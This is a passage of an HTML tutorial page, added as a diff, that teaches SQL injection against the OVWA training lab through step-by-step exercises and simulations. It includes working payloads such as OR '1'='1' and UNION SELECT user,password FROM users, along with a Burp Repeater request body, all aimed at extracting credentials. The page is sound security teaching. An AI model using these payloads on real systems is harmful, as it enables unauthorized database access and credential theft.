@@ -1,0 +1,1566 @@
+﻿<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SQL Injection Training - OVWA, Blind, NoSQL and PortSwigger Labs</title>
+<style>
+:root{--bg:#0a0e17;--bg2:#111827;--bg3:#1a2236;--bg4:#232d44;--cyan:#00e5ff;--purple:#a855f7;--green:#22c55e;--amber:#f59e0b;--red:#ef4444;--text:#e2e8f0;--text2:#94a3b8;--text3:#64748b;--border:#1e293b;--border2:#334155;--mono:'Cascadia Code','Fira Code','SF Mono',Consolas,monospace;--sans:'Inter','Segoe UI',system-ui,sans-serif;--sidebar-w:280px}
+*{margin:0;padding:0;box-sizing:border-box}
+html{scroll-behavior:smooth;scroll-padding-top:50px}
+body{font-family:var(--sans);background:var(--bg);color:var(--text);line-height:1.7;overflow-x:hidden}
+::-webkit-scrollbar{width:6px}::-webkit-scrollbar-track{background:var(--bg2)}::-webkit-scrollbar-thumb{background:var(--border2);border-radius:3px}
+.sidebar{position:fixed;top:0;left:0;width:var(--sidebar-w);height:100vh;background:var(--bg2);border-right:1px solid var(--border);overflow-y:auto;z-index:100;transition:transform .3s}
+.sidebar-header{padding:20px 16px 12px;border-bottom:1px solid var(--border)}
+.sidebar-header h2{font-size:15px;color:var(--cyan);letter-spacing:.5px}
+.sidebar-header p{font-size:11px;color:var(--text3);margin-top:2px}
+.nav-search{padding:10px 16px}
+.nav-search input{width:100%;padding:7px 10px;border-radius:6px;border:1px solid var(--border2);background:var(--bg);color:var(--text);font-size:12px;outline:none}
+.nav-search input:focus{border-color:var(--cyan)}
+.nav-list{list-style:none;padding:4px 0}
+.nav-list li a{display:block;padding:6px 16px;color:var(--text2);text-decoration:none;font-size:12.5px;transition:all .15s;border-left:3px solid transparent}
+.nav-list li a:hover,.nav-list li a.active{color:var(--cyan);background:rgba(0,229,255,.05);border-left-color:var(--cyan)}
+.nav-list li a.sub{padding-left:32px;font-size:11.5px;color:var(--text3)}
+.nav-list li a.sub:hover,.nav-list li a.sub.active{color:var(--purple)}
+.nav-section{padding:8px 16px 4px;font-size:10px;text-transform:uppercase;letter-spacing:1.2px;color:var(--text3);font-weight:700}
+.hamburger{display:none;position:fixed;top:12px;left:12px;z-index:200;background:var(--bg3);border:1px solid var(--border2);border-radius:6px;padding:8px 10px;cursor:pointer}
+.hamburger span{display:block;width:18px;height:2px;background:var(--cyan);margin:3px 0;transition:all .3s}
+.main{margin-left:var(--sidebar-w);padding:0 0 80px}
+.hero{position:relative;padding:60px 40px 50px;background:linear-gradient(135deg,var(--bg2),var(--bg));border-bottom:1px solid var(--border);overflow:hidden}
+.hero::before{content:'';position:absolute;top:-50%;right:-20%;width:600px;height:600px;background:radial-gradient(circle,rgba(0,229,255,.08),transparent 70%);pointer-events:none}
+.hero h1{font-size:clamp(28px,4vw,42px);font-weight:800;background:linear-gradient(135deg,var(--cyan),var(--purple));-webkit-background-clip:text;-webkit-text-fill-color:transparent;margin-bottom:8px}
+.hero .subtitle{font-size:16px;color:var(--text2);max-width:700px;margin-bottom:20px}
+.hero-chips{display:flex;flex-wrap:wrap;gap:6px;margin-bottom:16px}
+.chip{padding:4px 12px;border-radius:20px;font-size:11px;font-weight:600;border:1px solid var(--border2);color:var(--text2);background:var(--bg3)}
+.chip.accent{border-color:var(--cyan);color:var(--cyan)}
+.hero-badge{display:inline-block;padding:5px 14px;border-radius:4px;background:rgba(34,197,94,.12);border:1px solid rgba(34,197,94,.3);color:var(--green);font-size:12px;font-weight:600}
+.learning-path{display:flex;flex-wrap:wrap;gap:0;padding:20px 40px 30px;border-bottom:1px solid var(--border);background:var(--bg2)}
+.lp-item{display:flex;align-items:center}
+.lp-step{padding:6px 14px;border-radius:4px;font-size:11px;font-weight:600;background:var(--bg3);border:1px solid var(--border2);color:var(--text2);white-space:nowrap}
+.lp-arrow{color:var(--text3);font-size:14px;margin:0 4px}
+.lp-item:last-child .lp-arrow{display:none}
+.content{max-width:960px;margin:0 auto;padding:20px 40px}
+h2.st{font-size:26px;font-weight:700;color:var(--cyan);margin:50px 0 8px;padding-top:20px;border-top:1px solid var(--border)}
+h3.sb{font-size:20px;font-weight:600;color:var(--purple);margin:30px 0 8px}
+h4.sm{font-size:16px;font-weight:600;color:var(--text);margin:24px 0 8px}
+p,.content p{margin-bottom:12px;color:var(--text2);font-size:14.5px}
+.content ul,.content ol{margin:8px 0 16px 20px;color:var(--text2);font-size:14px}
+.content li{margin-bottom:4px}
+strong{color:var(--text)}
+a{color:var(--cyan);text-decoration:none}
+a:hover{text-decoration:underline}
+.dia{background:var(--bg2);border:1px solid var(--border);border-radius:8px;padding:20px;margin:16px 0;font-family:var(--mono);font-size:13px;color:var(--text2);white-space:pre;line-height:1.8;overflow-x:auto}
+.tc{background:var(--bg2);border:1px solid var(--border);border-radius:10px;margin:20px 0;overflow:hidden}
+.tc-h{padding:14px 20px;background:var(--bg3);border-bottom:1px solid var(--border);display:flex;align-items:center;gap:10px}
+.tc-h .sn{background:var(--cyan);color:var(--bg);width:28px;height:28px;border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:12px;font-weight:700;flex-shrink:0}
+.tc-h h4{font-size:14px;font-weight:700;color:var(--text)}
+.tc-b{padding:16px 20px}
+.tc-b .f{margin-bottom:12px}
+.tc-b .fl{font-size:10px;text-transform:uppercase;letter-spacing:1px;font-weight:700;margin-bottom:4px}
+.fl.act{color:var(--cyan)}.fl.pay{color:var(--purple)}.fl.why{color:var(--amber)}.fl.int{color:var(--green)}.fl.obs{color:var(--text)}.fl.pro{color:var(--cyan)}.fl.mnd{color:var(--purple)}.fl.mis{color:var(--red)}.fl.nxt{color:var(--green)}
+.tc-b .f p{font-size:13px;margin-bottom:4px}
+.ib{border-radius:8px;padding:14px 18px;margin:16px 0;font-size:13px;border:1px solid}
+.ib.why{background:rgba(0,229,255,.06);border-color:rgba(0,229,255,.2);color:var(--cyan)}
+.ib.war{background:rgba(245,158,11,.06);border-color:rgba(245,158,11,.2);color:var(--amber)}
+.ib.dan{background:rgba(239,68,68,.06);border-color:rgba(239,68,68,.2);color:var(--red)}
+.ib.suc{background:rgba(34,197,94,.06);border-color:rgba(34,197,94,.3);color:var(--green)}
+.ib.key{background:rgba(168,85,247,.06);border-color:rgba(168,85,247,.2);color:var(--purple)}
+.ib strong{display:block;margin-bottom:4px}
+.cb{position:relative;background:var(--bg);border:1px solid var(--border2);border-radius:8px;margin:12px 0;overflow:hidden}
+.cb .ct{padding:8px 14px;font-size:11px;font-weight:700;color:var(--text3);background:var(--bg3);border-bottom:1px solid var(--border);text-transform:uppercase;letter-spacing:.8px;display:flex;justify-content:space-between;align-items:center}
+.cb .ct .la{color:var(--purple)}
+.cpbtn{padding:4px 10px;border-radius:4px;border:1px solid var(--border2);background:var(--bg2);color:var(--text3);font-size:10px;cursor:pointer;transition:all .2s}
+.cpbtn:hover{border-color:var(--cyan);color:var(--cyan)}
+.cpbtn.cpd{border-color:var(--green);color:var(--green)}
+.cb pre{padding:14px 16px;overflow-x:auto;font-family:var(--mono);font-size:13px;line-height:1.7;color:var(--text2);white-space:pre}
+.cb pre .kw{color:var(--cyan)}.cb pre .st{color:var(--green)}.cb pre .cm{color:var(--text3)}.cb pre .op{color:var(--purple)}
+.ctbl{width:100%;border-collapse:collapse;margin:16px 0;font-size:13px}
+.ctbl th{text-align:left;padding:10px 14px;background:var(--bg3);border:1px solid var(--border);color:var(--cyan);font-size:12px;text-transform:uppercase;letter-spacing:.5px}
+.ctbl td{padding:10px 14px;border:1px solid var(--border);color:var(--text2);vertical-align:top}
+.ctbl tr:hover td{background:rgba(0,229,255,.02)}
+.lc{background:var(--bg2);border:1px solid var(--border);border-radius:12px;margin:30px 0;overflow:hidden}
+.lc-t{padding:20px 24px;background:linear-gradient(135deg,rgba(0,229,255,.08),rgba(168,85,247,.08));border-bottom:1px solid var(--border)}
+.lc-t h3{font-size:20px;color:var(--text);margin-bottom:6px}
+.lm{display:flex;flex-wrap:wrap;gap:12px;margin-top:10px}
+.lm span{font-size:11px;padding:3px 10px;border-radius:4px;background:var(--bg3);border:1px solid var(--border2);color:var(--text3)}
+.lm span b{color:var(--text2)}
+.lc-b{padding:20px 24px}
+.sc{background:var(--bg2);border:1px solid var(--border);border-radius:10px;margin:20px 0;overflow:hidden}
+.sc-h{padding:14px 20px;background:var(--bg3);border-bottom:1px solid var(--border);display:flex;justify-content:space-between;align-items:center}
+.sc-h h4{font-size:14px;color:var(--cyan)}
+.sc-b{padding:20px}
+.sr{display:flex;gap:10px;flex-wrap:wrap;margin-bottom:10px}
+.sb{padding:8px 16px;border-radius:6px;border:1px solid var(--border2);background:var(--bg3);color:var(--text2);font-size:12px;cursor:pointer;transition:all .2s;font-family:var(--sans)}
+.sb:hover{border-color:var(--cyan);color:var(--cyan)}
+.sb.act{background:rgba(0,229,255,.1);border-color:var(--cyan);color:var(--cyan)}
+.so{background:var(--bg);border:1px solid var(--border);border-radius:6px;padding:14px;font-family:var(--mono);font-size:12px;color:var(--text2);min-height:60px;margin-top:10px;white-space:pre-wrap;line-height:1.8}
+.sf{display:flex;align-items:center;gap:8px;flex-wrap:wrap;margin:10px 0}
+.sn2{padding:6px 12px;border-radius:4px;background:var(--bg3);border:1px solid var(--border2);font-size:11px;color:var(--text2);white-space:nowrap}
+.sn2.hi{border-color:var(--cyan);color:var(--cyan);background:rgba(0,229,255,.08)}
+.sn2.dn{border-color:var(--red);color:var(--red);background:rgba(239,68,68,.08)}
+.sa{color:var(--text3);font-size:12px}
+.sir{display:flex;gap:8px;margin-bottom:10px;align-items:center}
+.si{padding:8px 12px;border-radius:6px;border:1px solid var(--border2);background:var(--bg);color:var(--text);font-family:var(--mono);font-size:13px;flex:1;outline:none}
+.si:focus{border-color:var(--cyan)}
+.td{font-family:var(--mono);font-size:28px;font-weight:700;color:var(--amber);margin:10px 0}
+.tb{height:4px;background:var(--bg);border-radius:2px;overflow:hidden;margin:8px 0}
+.tbf{height:100%;background:var(--amber);border-radius:2px;transition:width .1s linear;width:0}
+.pbw{position:fixed;top:0;left:var(--sidebar-w);right:0;height:3px;background:var(--bg);z-index:50}
+.pbf{height:100%;background:linear-gradient(90deg,var(--cyan),var(--purple));width:0;transition:width .2s}
+.kb{margin:16px 0;border:1px solid var(--border);border-radius:8px;overflow:hidden}
+.kb-q{padding:12px 16px;background:var(--bg3);cursor:pointer;font-size:13px;font-weight:600;color:var(--text);display:flex;justify-content:space-between;align-items:center}
+.kb-q::after{content:'\25B6';font-size:10px;color:var(--text3);transition:transform .2s}
+.kb.open .kb-q::after{transform:rotate(90deg)}
+.kb-a{padding:0 16px;max-height:0;overflow:hidden;transition:all .3s;font-size:13px;color:var(--text2)}
+.kb.open .kb-a{padding:12px 16px;max-height:400px;border-top:1px solid var(--border)}
+.bt{position:fixed;bottom:24px;right:24px;width:40px;height:40px;border-radius:50%;background:var(--bg3);border:1px solid var(--border2);color:var(--cyan);font-size:18px;cursor:pointer;z-index:50;display:none;align-items:center;justify-content:center;transition:all .2s}
+.bt:hover{border-color:var(--cyan);background:rgba(0,229,255,.1)}
+.pw-g{display:flex;gap:3px;flex-wrap:wrap;margin:10px 0}
+.pw-c{width:28px;height:32px;border-radius:4px;background:var(--bg3);border:1px solid var(--border2);display:flex;align-items:center;justify-content:center;font-family:var(--mono);font-size:13px;color:var(--text3)}
+.pw-c.fnd{border-color:var(--green);color:var(--green);background:rgba(34,197,94,.08)}
+.pw-c.tst{border-color:var(--amber);color:var(--amber);background:rgba(245,158,11,.08)}
+.cdr{display:flex;gap:4px;flex-wrap:wrap;margin:6px 0}
+.cd{padding:2px 6px;border-radius:3px;font-family:var(--mono);font-size:11px;background:var(--bg3);border:1px solid var(--border2);color:var(--text3)}
+.cd.cor{background:rgba(34,197,94,.15);border-color:var(--green);color:var(--green)}
+.cd.wrg{background:rgba(239,68,68,.08);border-color:var(--red);color:var(--red);opacity:.4}
+@media(max-width:900px){.sidebar{transform:translateX(-100%)}.sidebar.open{transform:translateX(0)}.hamburger{display:block}.main{margin-left:0}.hero{padding:50px 20px 40px}.content{padding:20px 16px}.learning-path{padding:16px}.pbw{left:0}}
+@media(max-width:600px){.hero h1{font-size:22px}.lm{flex-direction:column}.ctbl{font-size:11px}.ctbl th,.ctbl td{padding:6px 8px}}
+@keyframes fadeIn{from{opacity:0;transform:translateY(10px)}to{opacity:1;transform:translateY(0)}}
+.animate-in{animation:fadeIn .4s ease}
+</style>
+</head>
+<body>
+<div class="pbw"><div class="pbf" id="progressBar"></div></div>
+<button class="hamburger" id="hamburger" aria-label="Toggle menu"><span></span><span></span><span></span></button>
+<nav class="sidebar" id="sidebar">
+<div class="sidebar-header"><h2>SQL INJECTION</h2><p>Training Lab Guide</p></div>
+<div class="nav-search"><input type="text" id="navSearch" placeholder="Search topics..." aria-label="Search"></div>
+<ul class="nav-list" id="navList">
+<li class="nav-section">Fundamentals</li>
+<li><a href="#sqli-fund" class="active">SQL Injection Fundamentals</a></li>
+<li class="nav-section">OVWA SQL Injection</li>
+<li><a href="#ovwa-low" class="sub">LOW - Basic Injection</a></li>
+<li><a href="#ovwa-union" class="sub">UNION-Based SQLi</a></li>
+<li><a href="#ovwa-med" class="sub">MEDIUM - Burp Suite</a></li>
+<li><a href="#ovwa-high" class="sub">HIGH - Session Flow</a></li>
+<li class="nav-section">Blind SQL Injection</li>
+<li><a href="#blind-fund" class="sub">Blind Fundamentals</a></li>
+<li><a href="#blind-low" class="sub">Blind LOW</a></li>
+<li><a href="#blind-med" class="sub">Blind MEDIUM</a></li>
+<li><a href="#blind-high" class="sub">Blind HIGH</a></li>
+<li class="nav-section">SQLMap</li>
+<li><a href="#sqlmap-setup" class="sub">Windows Setup</a></li>
+<li><a href="#sqlmap-enum" class="sub">Detection &amp; Enumeration</a></li>
+<li class="nav-section">NoSQL</li>
+<li><a href="#nosql" class="sub">NoSQL Fundamentals</a></li>
+<li class="nav-section">PortSwigger Labs</li>
+<li><a href="#ps-lab1" class="sub">Lab 1 - Conditional Responses</a></li>
+<li><a href="#ps-lab2" class="sub">Lab 2 - Conditional Errors</a></li>
+<li><a href="#ps-lab3" class="sub">Lab 3 - Visible Errors</a></li>
+<li><a href="#ps-lab4" class="sub">Lab 4 - OOB Interaction</a></li>
+<li><a href="#ps-lab5" class="sub">Lab 5 - OOB Exfiltration</a></li>
+<li class="nav-section">Reference</li>
+<li><a href="#mental" class="sub">Mental Models</a></li>
+<li><a href="#cheat" class="sub">Cheat Sheet</a></li>
+<li><a href="#defense" class="sub">Defensive Perspective</a></li>
+<li><a href="#kcheck" class="sub">Knowledge Check</a></li>
+</ul>
+</nav>
+<main class="main">
+<section class="hero" id="top">
+<h1>SQL Injection</h1>
+<p class="subtitle">From Query Manipulation to Blind &amp; Out-of-Band Exploitation - A practical learning path covering OVWA, Burp Suite, SQLMap, Blind SQL Injection, NoSQL Injection and PortSwigger Web Security Academy labs.</p>
+<div class="hero-chips">
+<span class="chip accent">SQL Injection</span><span class="chip">Blind SQLi</span><span class="chip">Burp Suite</span><span class="chip">SQLMap</span><span class="chip">MySQL/MariaDB</span><span class="chip">Oracle</span><span class="chip">NoSQL</span><span class="chip">OAST</span><span class="chip">PortSwigger</span>
+</div>
+<span class="hero-badge">&#10003; Authorized Lab Training</span>
+</section>
+<div class="learning-path" id="learningPath">
+<div class="lp-item"><span class="lp-step">SQL Fundamentals</span><span class="lp-arrow">&rarr;</span></div>
+<div class="lp-item"><span class="lp-step">SQL Injection</span><span class="lp-arrow">&rarr;</span></div>
+<div class="lp-item"><span class="lp-step">UNION</span><span class="lp-arrow">&rarr;</span></div>
+<div class="lp-item"><span class="lp-step">Burp Repeater</span><span class="lp-arrow">&rarr;</span></div>
+<div class="lp-item"><span class="lp-step">Blind SQLi</span><span class="lp-arrow">&rarr;</span></div>
+<div class="lp-item"><span class="lp-step">Boolean Oracle</span><span class="lp-arrow">&rarr;</span></div>
+<div class="lp-item"><span class="lp-step">Time Oracle</span><span class="lp-arrow">&rarr;</span></div>
+<div class="lp-item"><span class="lp-step">SQLMap</span><span class="lp-arrow">&rarr;</span></div>
+<div class="lp-item"><span class="lp-step">Conditional Errors</span><span class="lp-arrow">&rarr;</span></div>
+<div class="lp-item"><span class="lp-step">Visible Errors</span><span class="lp-arrow">&rarr;</span></div>
+<div class="lp-item"><span class="lp-step">OOB</span><span class="lp-arrow">&rarr;</span></div>
+<div class="lp-item"><span class="lp-step">OOB Exfiltration</span><span class="lp-arrow">&rarr;</span></div>
+<div class="lp-item"><span class="lp-step">NoSQL Injection</span></div>
+</div>
+<div class="content">
+<!-- 01 FUNDAMENTALS -->
+<h2 class="st" id="sqli-fund">01 - SQL Injection Fundamentals</h2>
+<h4>Understanding the Attack Surface</h4>
+<p>Before any payloads, students need one mental model of how data flows from the browser to the database and back.</p>
+<div class="dia">Browser
+   &#8595;
+HTTP Request
+   &#8595;
+Web Application / PHP
+   &#8595;
+SQL Query is constructed
+   &#8595;
+MySQL / MariaDB
+   &#8595;
+Result
+   &#8595;
+Application
+   &#8595;
+HTTP Response</div>
+<p>Suppose OVWA receives <code>id=1</code>. The backend might conceptually execute:</p>
+<div class="cb"><div class="ct"><span class="la">SQL</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre><span class="kw">SELECT</span> first_name, last_name
+<span class="kw">FROM</span> users
+<span class="kw">WHERE</span> user_id = <span class="st">'1'</span>;</pre></div>
+<p>There is nothing malicious about this. The vulnerability occurs when the developer constructs the SQL statement by directly combining user-controlled input with SQL syntax.</p>
+<div class="dia">$id = $_GET['id'];
+
+$query = "SELECT first_name, last_name
+          FROM users
+          WHERE user_id = '$id'";</div>
+<p>Now the security boundary disappears:</p>
+<table class="ctbl"><tr><th>Developer Expects</th><th>Vulnerable Application Permits</th></tr><tr><td>User input &rarr; DATA</td><td>User input &rarr; part of SQL QUERY</td></tr></table>
+<div class="ib why"><strong>WHY THIS WORKS</strong>The central reason SQL injection exists is that user input crosses the trust boundary from data into query logic. The attacker-controlled value changes the structure and meaning of the SQL statement itself.</div>
+
+<div class="sc" id="sim-qb">
+<div class="sc-h"><h4>Simulation - SQL Query Builder</h4></div>
+<div class="sc-b">
+<div class="sir">
+<label style="font-size:12px;color:var(--text3)">User ID:</label>
+<input type="text" class="si" id="qbInput" value="1" style="max-width:120px">
+<button class="sb" onclick="runQB()">Execute</button>
+<select id="qbPayload" class="sb" style="background:var(--bg);color:var(--text)">
+<option value="normal">Normal input (1)</option>
+<option value="sqli1">1' OR '1'='1' #</option>
+<option value="union">' UNION SELECT user,password FROM users -- #</option>
+</select>
+</div>
+<div class="so" id="qbOutput">SELECT first_name, last_name
+FROM users
+WHERE user_id = '1';</div>
+<div class="ib why" style="margin-top:10px"><strong>WHAT HAPPENS INTERNALLY</strong><div id="qbExp">The database executes a simple WHERE clause looking for user_id = 1. Nothing malicious.</div></div>
+</div></div>
+
+<div class="ib key"><strong>KEY TAKEAWAY</strong>SQL injection is not about memorizing payloads. It is about understanding that user-controlled input can change the database query's logical meaning. That is the fundamental problem.</div>
+
+<!-- 02 OVWA SQL INJECTION -->
+<h2 class="st" id="ovwa-sqli">02 - OVWA SQL Injection</h2>
+<h3 class="sb" id="ovwa-low">OVWA SQL Injection - LOW</h3>
+
+<div class="tc"><div class="tc-h"><span class="sn">1</span><h4>Establish Normal Behaviour</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>Enter <code>1</code> into the User ID field and submit.</p></div>
+<div class="f"><div class="fl pay">CONCEPTUAL QUERY</div><div class="cb"><div class="ct"><span class="la">SQL</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre><span class="kw">SELECT</span> first_name, last_name
+<span class="kw">FROM</span> users
+<span class="kw">WHERE</span> user_id = <span class="st">'1'</span>;</pre></div></div>
+<div class="f"><div class="fl why">WHY ARE WE DOING THIS?</div><p>Establish a baseline. You need to know what the application does normally before manipulating the query.</p></div>
+<div class="f"><div class="fl obs">EXPECTED OBSERVATION</div><p>OVWA returns the user corresponding to ID 1 (first name, last name).</p></div>
+<div class="f"><div class="fl pro">WHAT DOES THIS PROVE?</div><p>User-controlled input is reaching a database query. That does not prove SQLi yet, but it identifies an interesting input.</p></div>
+<div class="f"><div class="fl mnd">ATTACKER MINDSET</div><p>"The application takes my input and uses it in a database operation. What happens if I change what the query means?"</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">2</span><h4>Manipulate the Condition</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>Enter the following into the User ID field:</p></div>
+<div class="f"><div class="fl pay">PAYLOAD</div><div class="cb"><div class="ct"><span class="la">SQLi Payload</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>1' <span class="kw">OR</span> <span class="st">'1'</span>=<span class="st">'1'</span>#</pre></div></div>
+<div class="f"><div class="fl why">WHY ARE WE DOING THIS?</div><p>Break the original WHERE clause and introduce a condition that is always TRUE.</p></div>
+<div class="f"><div class="fl int">WHAT HAPPENS INTERNALLY?</div>
+<p><strong>1'</strong> closes the original quoted value</p>
+<p><strong>OR</strong> introduces another condition</p>
+<p><strong>'1'='1'</strong> always TRUE</p>
+<p><strong>#</strong> comments out remaining MySQL syntax</p>
+<div class="dia">Original:  WHERE user_id = '1'
+
+After:     WHERE user_id = '1' OR '1'='1' # ...'
+
+Since '1'='1' is TRUE, the WHERE condition becomes true for many rows.</div></div>
+<div class="f"><div class="fl obs">EXPECTED OBSERVATION</div><p>OVWA returns multiple users - not just one. The query matched all rows because the OR condition is always true.</p></div>
+<div class="f"><div class="fl pro">WHAT DOES THIS PROVE?</div><p>Your input changed the database query's logical meaning. That is SQL injection.</p></div>
+<div class="f"><div class="fl mnd">ATTACKER MINDSET</div><p>"I can control the logical evaluation of the query. What else can I make the database do?"</p></div>
+<div class="f"><div class="fl nxt">NEXT QUESTION</div><p>Can I make the database return information that the application was never designed to show?</p></div>
+</div></div>
+
+<h3 class="sb" id="ovwa-union">UNION-Based SQL Injection</h3>
+<p>Next we moved beyond changing a condition. The attacker asks: <strong>Can I make the database return information that the application was never designed to show?</strong></p>
+<p>SQL UNION combines the result of two compatible SELECT statements.</p>
+<div class="dia">SELECT first_name, last_name
+FROM users
+WHERE user_id = '1'
+
+UNION
+
+SELECT user, password
+FROM users;</div>
+<p>The first query was intended by the developer. The second query is attacker-influenced.</p>
+
+<div class="tc"><div class="tc-h"><span class="sn">3</span><h4>UNION Attack - Extract Credentials</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>Enter the following into the User ID field:</p></div>
+<div class="f"><div class="fl pay">PAYLOAD</div><div class="cb"><div class="ct"><span class="la">SQLi Payload</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre><span class="st">'</span> <span class="kw">UNION SELECT</span> user, password <span class="kw">FROM</span> users -- <span class="cm">#</span></pre></div></div>
+<div class="f"><div class="fl why">WHY ARE WE DOING THIS?</div><p>Force the application to display data from the users table including usernames and password values.</p></div>
+<div class="f"><div class="fl int">WHAT HAPPENS INTERNALLY?</div><div class="dia">Originally:
+Input &#8594; ID lookup &#8594; Database &#8594; First name + surname
+
+After injection:
+Input &#8594; Original SELECT + Attacker-controlled SELECT
+     &#8594; Database &#8594; Original results + unintended data</div></div>
+<div class="f"><div class="fl obs">EXPECTED OBSERVATION</div><p>OVWA returns all users with their usernames and password hashes. The attacker is no longer merely selecting a legitimate row - they are influencing what data the database returns.</p></div>
+<div class="f"><div class="fl pro">WHAT DOES THIS PROVE?</div><p>A major escalation: the attacker controls what the database returns, not just which row is selected.</p></div>
+</div></div>
+
+<div class="ib war"><strong>COMMON MISTAKE</strong>You cannot simply put <code>UNION SELECT anything</code> into every SQLi. The queries need compatible result structures. If the original query returns 2 columns, your UNION must also return 2 columns. Students should always determine: How many columns? Which columns accept useful data types? Then construct a compatible UNION SELECT.</div>
+
+<div class="sc" id="sim-bool"><div class="sc-h"><h4>Simulation - Boolean Blind Oracle</h4></div>
+<div class="sc-b">
+<div class="sr">
+<button class="sb" onclick="simBool('true')">Send TRUE Condition</button>
+<button class="sb" onclick="simBool('false')">Send FALSE Condition</button>
+</div>
+<div class="so" id="boolOut">Click a button to test a Boolean condition against the database...</div>
+<div class="sf" id="boolFlow" style="display:none">
+<div class="sn2">Database condition</div><span class="sa">&rarr;</span>
+<div class="sn2 hi" id="boolRes">TRUE</div><span class="sa">&rarr;</span>
+<div class="sn2" id="boolResp">"User ID exists"</div>
+</div>
+</div></div>
+
+<h3 class="sb" id="ovwa-med">OVWA SQL Injection - MEDIUM</h3>
+<p>Medium level introduced an important practical difference. Instead of typing everything into the obvious low-level interface, we intercepted the request using Burp Suite.</p>
+<div class="dia">Browser
+   &#8595;
+Burp Proxy
+   &#8595;
+Intercept/capture request
+   &#8595;
+Send to Repeater
+   &#8595;
+Modify parameter
+   &#8595;
+Send request
+   &#8595;
+Observe response</div>
+<p><strong>Why introduce Burp here?</strong> Because real penetration testing is not always "type payload into textbox." The vulnerable parameter might be a GET parameter, POST body, Cookie, JSON, HTTP header, hidden field, or API parameter. Burp gives us direct control over the HTTP request.</p>
+
+<div class="tc"><div class="tc-h"><span class="sn">4</span><h4>Medium - Burp Repeater Workflow</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>1. Set Security Level to Medium. 2. Open SQL Injection. 3. Submit a normal request. 4. Capture it in Burp Proxy. 5. Send to Repeater. 6. Modify the <code>id</code> parameter in the POST body.</p></div>
+<div class="f"><div class="fl pay">PAYLOAD (in Repeater)</div><div class="cb"><div class="ct"><span class="la">HTTP POST Body</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>id=<span class="st">1 UNION SELECT user, password FROM users --</span>&amp;Submit=Submit</pre></div></div>
+<div class="f"><div class="fl int">WHAT HAPPENS INTERNALLY?</div><p>The same vulnerability exists. The backend still places attacker-controlled data into a dynamically constructed query.</p></div>
+<div class="f"><div class="fl pro">WHAT DOES THIS PROVE?</div><p>Changing the frontend/input mechanism does not automatically fix SQL injection. The security question remains: what happens to this value after it reaches the server? If the backend still places attacker-controlled data into a dynamically constructed query, SQLi can remain possible.</p></div>
+</div></div>
+
+<h3 class="sb" id="ovwa-high">OVWA SQL Injection - HIGH</h3>
+<p>At High, OVWA changes how the value reaches the vulnerable SQL query. The ID is submitted through a different page/popup and then passed using application/session state.</p>
+<div class="ib key"><strong>KEY LESSON</strong>High does not necessarily mean a completely different SQL injection technique. The input flow is less obvious. The source changes - the dangerous SQL construction is what matters.</div>
+
+<div class="tc"><div class="tc-h"><span class="sn">5</span><h4>High - Different Input, Same Vulnerability</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>1. Set Security Level to High. 2. Open SQL Injection. 3. Use the popup/input mechanism presented by OVWA (not the main URL). 4. Enter <code>1</code> to establish baseline.</p></div>
+<div class="f"><div class="fl pay">PAYLOAD (through the High input mechanism)</div><div class="cb"><div class="ct"><span class="la">SQLi Payload</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre><span class="st">'</span> <span class="kw">UNION SELECT</span> user,password <span class="kw">FROM</span> users -- <span class="cm">#</span></pre></div></div>
+<div class="f"><div class="fl int">WHAT HAPPENS INTERNALLY?</div><div class="dia">HIGH flow:
+
+Attacker
+   &#8595;
+Different input page
+   &#8595;
+Application/session handling
+   &#8595;
+ID value
+   &#8595;
+Same kind of vulnerable SQL query</div></div>
+<div class="f"><div class="fl pro">WHAT DOES THIS PROVE?</div><p>The SQL injection sink can still exist even if the input came through a popup, session, cookie, POST request, GET request, or API request. The source changes. The dangerous SQL construction is what matters.</p></div>
+<div class="f"><div class="fl mis">COMMON MISTAKE</div><p>Do not assume High requires a stronger SQL payload. The payload is the same - only the injection delivery path changes.</p></div>
+</div></div>
+<!-- 03 BLIND FUNDAMENTALS -->
+<h2 class="st" id="blind-fund">03 - Blind SQL Injection Fundamentals</h2>
+<p>In ordinary SQLi, the application directly displays database output. But sometimes the injection works while the application does not display the query results. That creates <strong>Blind SQL Injection</strong>.</p>
+<p>The attacker instead observes indirect signals:</p>
+<table class="ctbl"><tr><th>Type</th><th>Oracle / Signal</th></tr><tr><td>Boolean-based Blind SQLi</td><td>TRUE/FALSE changes page content or behaviour</td></tr><tr><td>Time-based Blind SQLi</td><td>Response delay indicates TRUE condition</td></tr></table>
+<div class="dia">Attacker supplies SQL condition
+             &#8595;
+Database evaluates condition
+        &#8592;             &#8594;
+      TRUE           FALSE
+       &#8595;               &#8595;
+ Response A        Response B
+
+The response becomes an oracle.</div>
+
+<div class="sc"><div class="sc-h"><h4>Simulation - Time-Based Blind SQLi</h4></div>
+<div class="sc-b">
+<div class="sr">
+<button class="sb" onclick="simTime('normal')">Normal Request</button>
+<button class="sb" onclick="simTime('sleep')">Timing Test (SLEEP(5))</button>
+</div>
+<div class="so" id="timeOut">Click a button to compare request timing...</div>
+<div class="tb"><div class="tbf" id="timerFill"></div></div>
+<div class="td" id="timerDisp" style="display:none">0.0s</div>
+</div></div>
+
+<!-- 04 BLIND LOW -->
+<h2 class="st" id="blind-low">04 - OVWA Blind SQL Injection - LOW</h2>
+
+<div class="tc"><div class="tc-h"><span class="sn">1</span><h4>Establish Valid/Invalid Behaviour</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>Open Vulnerabilities &rarr; SQL Injection (Blind). Set Security: Low. Enter <code>1</code>.</p></div>
+<div class="f"><div class="fl obs">EXPECTED OBSERVATION</div><p>OVWA indicates the user exists: "User ID exists in the database."</p></div>
